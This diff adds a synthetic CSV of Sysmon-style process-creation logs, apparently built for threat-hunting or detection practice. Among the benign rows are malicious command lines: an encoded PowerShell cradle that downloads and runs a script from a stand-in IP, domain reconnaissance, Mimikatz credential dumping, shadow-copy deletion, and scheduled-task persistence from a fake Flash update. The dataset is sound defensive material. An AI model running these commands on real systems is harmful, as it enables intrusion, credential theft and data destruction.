@@ -1,0 +1,15 @@
+UtcTime,Computer,User,Image,CommandLine,ParentImage,ProcessId,ParentProcessId,EventID,Hashes
+2026-11-21T11:02:00Z,HOST-A,EMPRESA\USER01,C:\Windows\System32\notepad.exe,notepad.exe C:\Users\USER01\Documents\lista.txt,C:\Windows\explorer.exe,3100,1100,1,
+2026-11-21T11:05:00Z,HOST-A,EMPRESA\USER01,C:\Users\USER01\AppData\Local\Microsoft\Teams\current\Teams.exe,Teams.exe --system-initiated,C:\Windows\explorer.exe,3200,1100,1,
+2026-11-21T11:30:00Z,HOST-A,EMPRESA\USER01,C:\Windows\System32\ipconfig.exe,ipconfig /all,C:\Windows\System32\cmd.exe,3300,3250,1,
+2026-11-21T13:14:00Z,HOST-B,EMPRESA\USER02,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,WINWORD.EXE /n C:\Users\USER02\Downloads\fatura_novembro.docm,C:\Windows\explorer.exe,4100,1200,1,
+2026-11-21T13:14:07Z,HOST-B,EMPRESA\USER02,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBhAC4AcABzADEAIgApAA==,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,4200,4100,1,
+2026-11-21T13:15:10Z,HOST-B,EMPRESA\USER02,C:\Windows\System32\whoami.exe,whoami /all,C:\Windows\System32\cmd.exe,4300,4250,1,
+2026-11-21T13:15:20Z,HOST-B,EMPRESA\USER02,C:\Windows\System32\net.exe,net group "domain admins" /domain,C:\Windows\System32\cmd.exe,4310,4250,1,
+2026-11-21T13:15:31Z,HOST-B,EMPRESA\USER02,C:\Windows\System32\nltest.exe,nltest /dclist:,C:\Windows\System32\cmd.exe,4320,4250,1,
+2026-11-21T13:22:00Z,HOST-B,EMPRESA\USER02,C:\Users\Public\m.exe,"m.exe ""privilege::debug"" ""sekurlsa::logonpasswords"" exit",C:\Windows\System32\cmd.exe,4400,4250,1,SHA256=AA11BB22CC33DD44EE55FF6677889900AABBCCDDEEFF00112233445566778899
+2026-11-21T14:05:00Z,HOST-C,EMPRESA\USER05,C:\Windows\System32\vssadmin.exe,vssadmin delete shadows /all /quiet,C:\Windows\System32\cmd.exe,5000,4900,1,
+2026-11-21T14:05:09Z,HOST-C,EMPRESA\USER05,C:\Windows\System32\bcdedit.exe,bcdedit /set {default} recoveryenabled No,C:\Windows\System32\cmd.exe,5010,4900,1,
+2026-11-21T15:40:00Z,HOST-E,EMPRESA\USER09,C:\Users\USER09\Downloads\FlashPlayer_update.exe,"""C:\Users\USER09\Downloads\FlashPlayer_update.exe""",C:\Program Files\Google\Chrome\Application\chrome.exe,7000,6900,1,SHA256=0F1E2D3C4B5A69788796A5B4C3D2E1F00F1E2D3C4B5A69788796A5B4C3D2E1F0
+2026-11-21T15:40:30Z,HOST-E,EMPRESA\USER09,C:\Windows\System32\schtasks.exe,schtasks /create /tn "AdobeUpdater" /tr C:\Users\Public\upd.exe /sc onlogon,C:\Users\USER09\Downloads\FlashPlayer_update.exe,7010,7000,1,
+2026-11-21T16:10:00Z,HOST-D,EMPRESA\USER07,C:\Program Files\Google\Chrome\Application\chrome.exe,chrome.exe,C:\Windows\explorer.exe,6000,1300,1,
